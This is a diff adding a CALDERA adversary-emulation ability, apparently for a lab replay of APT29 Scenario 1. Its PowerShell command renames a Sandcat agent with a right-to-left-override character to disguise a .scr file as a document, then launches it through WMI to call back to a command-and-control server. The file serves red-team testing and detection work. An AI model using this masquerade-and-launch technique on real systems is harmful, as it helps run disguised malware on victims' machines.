@@ -1,0 +1,70 @@
+- tactic: defense-evasion
+  technique_name: 'Masquerading: Right-to-Left Override'
+  technique_id: T1036.002
+  name: APT29 S1 RTLO Sandcat - lab
+  description: 'APT29 Scenario 1 lab adaptation: launches a verified Sandcat payload
+    under an RTLO filename. Replaces the original Pupy payload; expect a new agent
+    in rtlo_group.'
+  executors:
+  - name: psh
+    platform: windows
+    command: '$ErrorActionPreference = ''Stop'';
+
+      $src = Join-Path (Get-Location) ''apt29-lab-sandcat.scr'';
+
+      if (-not (Test-Path -LiteralPath $src -PathType Leaf)) { throw ''Lab payload
+      missing'' };
+
+      $dir = Join-Path $env:PUBLIC ''APT29Lab'';
+
+      New-Item -ItemType Directory -Path $dir -Force | Out-Null;
+
+      $dst = Join-Path $dir (([char]0x202E) + ''cod.3aka3.scr'');
+
+      if (Test-Path -LiteralPath $dst) { throw ''RTLO agent file already exists; restore
+      the clean snapshot'' };
+
+      Copy-Item -LiteralPath $src -Destination $dst;
+
+      $server = ''#{server}''.Replace(''\:'', '':'');
+
+      if ($server -notmatch ''^https?://'') { throw "Invalid CALDERA server: $server"
+      };
+
+      $command = ''"'' + $dst + ''" -server "'' + $server + ''" -group rtlo_group'';
+
+      $result = Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments
+      @{ CommandLine = $command; CurrentDirectory = $dir };
+
+      if ($result.ReturnValue -ne 0) { throw "Process creation failed: $($result.ReturnValue)"
+      };
+
+      Start-Sleep -Seconds 2;
+
+      $child = Get-CimInstance Win32_Process -Filter "ProcessId=$($result.ProcessId)";
+
+      if (-not $child) { throw ''New agent exited immediately'' };
+
+      Write-Output "Started PID $($result.ProcessId)";'
+    code: null
+    language: null
+    build_target: null
+    payloads:
+    - apt29-lab-sandcat.scr
+    uploads: []
+    timeout: 60
+    parsers: []
+    cleanup: []
+    variations: []
+    additional_info: {}
+  requirements: []
+  privilege: ''
+  repeatable: false
+  buckets:
+  - defense-evasion
+  additional_info: {}
+  access: {}
+  singleton: true
+  plugin: ''
+  delete_payload: true
+  id: 53e7c7b6-e063-4e58-8211-6354911a48f5
